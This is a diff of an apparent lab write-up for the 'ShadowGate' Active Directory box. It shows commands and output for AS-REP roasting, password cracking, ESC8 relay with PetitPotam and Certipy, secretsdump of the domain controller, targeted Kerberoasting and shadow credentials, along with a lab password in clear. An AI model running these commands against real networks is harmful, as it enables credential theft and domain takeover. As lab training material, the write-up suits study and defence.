@@ -1,6 +1,16 @@
-https://www.hacksmarter.org/courses/e7586073-d447-41db-8f8e-6bd22576556d/take/shadowgate#user-content-objective
+---
+description: A easy active directory box
+tags:
+  - smb
+  - asrep-roasting
+  - esc-8
+---
 
-# Objective
+# ShadowGate
+
+{% embed url="https://www.hacksmarter.org/courses/e7586073-d447-41db-8f8e-6bd22576556d/take/shadowgate#user-content-objective" %}
+
+## Objective
 
 **ShadowGate** recently completed a corporate acquisition that significantly expanded its internal network, user base, and application footprint. Several business-critical systems were migrated and consolidated under tight operational deadlines to minimize downtime and maintain service continuity.
 
@@ -10,13 +20,13 @@ The assessment will evaluate whether a motivated attacker with standard network 
 
 The Hack Smarter team has been authorized to perform a black box internal penetration test against the ShadowGate environment.
 
-# Initial Access
+## Initial Access
 
 The client has provided you with VPN access to their internal network, but no credentials.
 
-# Enumeration
+## Enumeration
 
-## Rustscan
+### Rustscan
 
 ```
 └─# rustscan -a 10.1.25.167 -- -sC -sV -Pn -oA Nmap/
@@ -402,7 +412,7 @@ Services : `HTTP , SMB , LDAP , RPC , RDP`
 
 Domain : `shadow.gate`
 
-- First let’s generate hosts file
+* First let’s generate hosts file
 
 ```
 nxc smb 10.1.25.167 --generate-hosts-file /etc/hosts
@@ -413,7 +423,7 @@ nxc smb 10.1.25.167 --generate-hosts-file /etc/hosts
 SMB         10.1.25.167     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:shadow.gate) (signing:True) (SMBv1:None) (Null Auth:True)
 ```
 
-## LDAP
+### LDAP
 
 ```
 ldapsearch -x -H ldap://dc01.shadow.gate -s base -b "" "(objectClass=*)" "*"
@@ -536,9 +546,9 @@ result: 0 Success
 # numEntries: 1
 ```
 
-## SMB
+### SMB
 
-- We try to enumerate `shares` and `users`
+* We try to enumerate `shares` and `users`
 
 ```
 nxc smb 10.1.25.167 -u 'Guest' -p '' --shares
@@ -602,9 +612,9 @@ SMB         10.1.25.167     445    DC01             amoss                       
 SMB         10.1.25.167     445    DC01             [] Enumerated 12 local users: SHADOW
 ```
 
-- Finally we were able to enumerate `users`
+* Finally we were able to enumerate `users`
 
-## RPC
+### RPC
 
 ```
 rpcclient -U '%'  10.1.25.167
@@ -657,9 +667,9 @@ password_properties: 0x00000008
 rpcclient $> exit
 ```
 
-# Access as jtrueblood
+## Access as jtrueblood
 
-- I have made a `usernames.txt` file using `nxc`
+* I have made a `usernames.txt` file using `nxc`
 
 ```
 nxc smb shadow.gate -u '' -p '' --users --users-export usernames.txt
@@ -686,7 +696,7 @@ SMB         10.1.25.167     445    DC01             [*] Enumerated 12 local user
 SMB         10.1.25.167     445    DC01             [*] Writing 12 local users to usernames.txt
 ```
 
-- I tried to check for `asrep` roasting
+* I tried to check for `asrep` roasting
 
 ```
 └─# nxc ldap shadow.gate -u usernames.txt -p '' --asreproast asrep_hashes.txt
@@ -696,8 +706,8 @@ LDAP        10.1.25.167     389    DC01             [*] Windows Server 2022 Buil
 LDAP        10.1.25.167     389    DC01             <REDACTED>
 ```
 
-- We were able to get `asrep` hash for the user `jtrueblood`
-- I tried to crack the hash with `john`
+* We were able to get `asrep` hash for the user `jtrueblood`
+* I tried to crack the hash with `john`
 
 ```
 └─# john asrep_hashes.txt -w=/usr/share/wordlists/rockyou.txt
@@ -711,7 +721,7 @@ Press 'q' or Ctrl-C to abort, 'h' for help, almost any other key for status
 Use the "--show" option to display all of the cracked passwords reliably
 ```
 
-- I tried to now enumerate `shares` now
+* I tried to now enumerate `shares` now
 
 ```
  └─# nxc smb shadow.gate -u jtrueblood -p blood_brothers --shares
@@ -728,11 +738,11 @@ SMB         10.1.25.167     445    DC01             NETLOGON        READ        
 SMB         10.1.25.167     445    DC01             SYSVOL          READ            Logon server share
 ```
 
-- We don’t find anything interesting!
+* We don’t find anything interesting!
 
-# Access as DC01$
+## Access as DC01$
 
-- I ran `certipy-ad` with the user `jtrueblood` creds
+* I ran `certipy-ad` with the user `jtrueblood` creds
 
 ```
 └─# certipy-ad find -u jtrueblood -p <REDACTED> -dc-ip 10.1.25.167 -vuln -stdout
@@ -784,10 +794,13 @@ Certificate Authorities
 Certificate Templates                   : [!] Could not find any certificate templates
 ```
 
-- We find `esc-8` vulnerability
-- We use `PetitPotam.py` along with `certipy-ad relay` and `certipy-ad auth` to exploit this
+* We find `esc-8` vulnerability
 
-[https://github.com/topotam/PetitPotam/blob/main/PetitPotam.py](https://github.com/topotam/PetitPotam/blob/main/PetitPotam.py)
+{% embed url="https://www.hackingarticles.in/adcs-esc8-ntlm-relay-to-ad-cs-http-endpoints/" %}
+
+* We use `PetitPotam.py` along with `certipy-ad relay` and `certipy-ad auth` to exploit this
+
+{% embed url="https://github.com/topotam/PetitPotam/blob/main/PetitPotam.py" %}
 
 ```
 python3 PetitPotam.py -u jtrueblood -p blood_brothers 10.200.132.225 10.1.25.167
@@ -853,17 +866,17 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
-- I was kept getting this issue with `certipy-ad relay` then i have asked chatgpt it found a workaround and found this issue documented and has a issue request on github
+* I was kept getting this issue with `certipy-ad relay` then i have asked chatgpt it found a workaround and found this issue documented and has a issue request on github
 
-[https://github.com/ly4k/Certipy/issues/372](https://github.com/ly4k/Certipy/issues/372)
+{% embed url="https://github.com/ly4k/Certipy/issues/372" %}
 
-[https://github.com/ly4k/Certipy/issues/342](https://github.com/ly4k/Certipy/issues/342)
+{% embed url="https://github.com/ly4k/Certipy/issues/342" %}
 
-- The workaround is you completely skip `certpy-ad` relay and use `impacket-ntlmrelayx` or add this paramter `-subject 'CN=DC01.shadow.gate``
+* The workaround is you completely skip `certpy-ad` relay and use `impacket-ntlmrelayx` or add this paramter \`-subject 'CN=DC01.shadow.gate\`\`
 
-[https://github.com/ly4k/Certipy/pull/366](https://github.com/ly4k/Certipy/pull/366)
+{% embed url="https://github.com/ly4k/Certipy/pull/366" %}
 
-[https://github.com/ly4k/Certipy/pull/390](https://github.com/ly4k/Certipy/pull/390)
+{% embed url="https://github.com/ly4k/Certipy/pull/390" %}
 
 ```
 certipy-ad relay -target 10.1.25.167 -template DomainController -subject 'CN=DC01.shadow.gate'
@@ -895,7 +908,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
-- Now we get `dc01$` NTLM hash
+* Now we get `dc01$` NTLM hash
 
 ```
 certipy-ad auth -pfx dc01.pfx -dc-ip 10.1.25.167
@@ -918,17 +931,17 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
-- I ran `secretsdump` with those creds
+* I ran `secretsdump` with those creds
 
 ```
 impacket-secretsdump 'shadow.gate/dc01$@10.1.25.167' -hashes <REDACTED>
 ```
 
-![secretsdump](ShadowGate/image.png)
+![secretsdump](<../.gitbook/assets/image (10).png>)
 
-# Extra Part
+## Extra Part
 
-- I run `bloodhound` with the creds of `jtrueblood`
+* I ran ran `nxc` to get `bloodhound` data with the creds of `jtrueblood`
 
 ```
 nxc ldap 10.1.25.167 -u jtrueblood -p blood_brothers --bloodhound -c all -d shadow.gate --dns-server 10.1.25.167
@@ -943,17 +956,18 @@ LDAP        10.1.25.167     389    DC01             Done in 0M 47S
 LDAP        10.1.25.167     389    DC01             Compressing output into /root/.nxc/logs/DC01_10.1.25.167_2026-12-05_180238_bloodhound.zip
 ```
 
-- We find that the user `jtrueblood` has `generic write` perms over the user `bbrown`
+* We find that the user `jtrueblood` has `generic write` perms over the user `bbrown`
 
-![image.png](ShadowGate/image%201.png)
+![Jtrueblood has generic write permission over the user bbrown](<../.gitbook/assets/image 1 (9).png>)
 
-- We can exploit this using two ways
+* We can exploit this using two ways
+
 1. targetedKerberoast
 2. ShadowCredentials Attack
 
-## TargetedKerberoast
+### TargetedKerberoast
 
-[https://github.com/ShutdownRepo/targetedKerberoast/blob/main/targetedKerberoast.py](https://github.com/ShutdownRepo/targetedKerberoast/blob/main/targetedKerberoast.py)
+{% embed url="https://github.com/ShutdownRepo/targetedKerberoast/blob/main/targetedKerberoast.py" %}
 
 ```
 python3 targetedKerberoast.py -d shadow.gate -u jtrueblood -p <REDACTED> --request-user bbrown -f john
@@ -967,7 +981,7 @@ python3 targetedKerberoast.py -d shadow.gate -u jtrueblood -p <REDACTED> --reque
 bbrown:$krb5tgs$23$*bbrown$SHADOW.GATE$shadow.gate/bbrown*$<REDACTED>
 ```
 
-- We crack it `john`
+* We crack it `john`
 
 ```
 john bbrown_krb.hash -w=/usr/share/wordlists/rockyou.txt
@@ -986,9 +1000,9 @@ Session completed
 
 ```
 
-## Shadow Credentials
+### Shadow Credentials
 
-- Using this we can `NTLM` hash of the account which we have `generic write` permission over
+* Using this we can `NTLM` hash of the account which we have `generic write` permission over
 
 ```
 certipy-ad shadow auto -u jtrueblood -p <REDACTED> -account bbrown -dc-ip 10.1.25.167
